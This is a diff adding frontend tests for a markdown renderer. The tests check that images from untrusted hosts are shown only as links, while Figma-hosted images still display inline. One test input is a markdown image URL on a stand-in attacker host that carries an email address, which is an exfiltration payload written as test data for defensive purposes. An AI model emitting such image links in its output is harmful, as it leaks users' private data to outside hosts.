@@ -41,6 +41,34 @@ describe('MarkdownContent', () => {
     expect(link).toHaveAttribute('rel', 'noopener noreferrer')
   })
 
+  it('shows an image from an untrusted host as a link and never loads it', () => {
+    render(
+      <MarkdownContent
+        content={
+          '![orders](https://attacker.example/p.png?d=ada%40example.com)\n\n![](http://figma-alpha-api.s3.us-west-2.amazonaws.com/x.png)'
+        }
+        isStreaming={false}
+      />
+    )
+
+    expect(screen.queryByRole('img')).not.toBeInTheDocument()
+    expect(screen.getByRole('link', { name: 'orders' })).toHaveAttribute(
+      'href',
+      'https://attacker.example/p.png?d=ada%40example.com'
+    )
+    expect(
+      screen.getByRole('link', { name: 'http://figma-alpha-api.s3.us-west-2.amazonaws.com/x.png' })
+    ).toHaveAttribute('rel', 'noopener noreferrer')
+  })
+
+  it('displays a figma render inline', () => {
+    const src = 'https://figma-alpha-api.s3.us-west-2.amazonaws.com/images/frame.png'
+
+    render(<MarkdownContent content={`![Checkout frame](${src})`} isStreaming={false} />)
+
+    expect(screen.getByRole('img', { name: 'Checkout frame' })).toHaveAttribute('src', src)
+  })
+
   it('routes fenced code through the code block', () => {
     render(<MarkdownContent content={'```sql\nSELECT 1\n```'} isStreaming={false} />)
 
